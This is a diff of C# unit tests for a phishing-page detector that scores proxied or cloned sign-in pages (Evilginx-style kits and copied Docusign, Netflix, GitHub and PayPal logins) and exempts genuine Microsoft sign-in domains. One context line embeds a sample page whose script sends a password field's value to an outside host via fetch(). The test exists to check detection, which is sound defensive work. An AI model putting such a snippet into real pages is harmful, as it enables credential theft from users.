@@ -144,6 +144,36 @@ public sealed class SharedPlatformTests
         Assert.Equal(ThreatVerdict.Suspicious, new StaticArtifactAnalyzer(new IocExtractor()).Analyze("a.html", System.Text.Encoding.ASCII.GetBytes($"<html>{Password}<script>fetch('https://{host}/a', {{ body: p.value }})</script></html>")).Verdict);
     }
 
+    /// <summary>
+    /// Kits such as Evilginx pass the real page on and keep the session, so a second factor does not help. The page has no
+    /// field for a password before its script has run.
+    /// </summary>
+    [Theory]
+    [InlineData("<title>Anything</title><script>$Config={\"urlGetCredentialType\":\"https://login.garden.example/a\",\"urlPost\":\"/b\"}</script>", 60)]
+    [InlineData("<title>Docusign</title><link rel='canonical' href='https://account.docusign.com/'><div id=app></div>", 50)]
+    [InlineData("<title>Netflix</title><meta property='og:url' content='https://www.netflix.com/au/login'>" + Password, 50)]
+    [InlineData("<title>Sign in</title><link href='https://github.com/login' rel=canonical>" + Password, 50)]
+    [InlineData("<!-- saved from url=(0032)https://www.paypal.com/signin?a=1 --><title>Hello</title>" + Password, 50)]
+    [InlineData("<title>Staff</title><link rel=canonical href='https://sso.contoso.com/'>" + Password, 50)]
+    [InlineData("<title>Our garden</title><link rel=canonical href='https://www.linkedin.com/pulse/our-garden'>", 0)]
+    [InlineData("<title>Members</title><link rel=canonical href='https://www.garden-club.org/login'>" + Password, 0)]
+    public void PagePassedOnOrCopied_IsNoticed(string html, int score)
+    {
+        var page = PageInspector.Inspect(html, new Uri("https://login.garden.example/a"), ["contoso.com"]);
+
+        Assert.Equal(score, page.Score);
+        Assert.Equal(score > 0, page.Findings.Any(f => f.Contains(PageInspector.AdversaryInTheMiddle)));
+    }
+
+    /// <summary>Microsoft lets customers have its sign-in page under a name of their own.</summary>
+    [Theory]
+    [InlineData("https://login.microsoftonline.com/a")]
+    [InlineData("https://garden.ciamlogin.com/a")]
+    [InlineData("https://garden.b2clogin.com/a")]
+    [InlineData("https://login.contoso.com/a")]
+    public void RealSignInPage_IsNoPhishing(string address) =>
+        Assert.Equal(0, PageInspector.Inspect("<title>Sign in to your account</title><script>$Config={\"urlGetCredentialType\":\"/a\",\"urlPost\":\"/b\"}</script>Microsoft" + Password, new Uri(address), ["contoso.com"]).Score);
+
     [Theory]
     [InlineData("login.microsoftonline.com")]
     [InlineData("login.windows.net")]
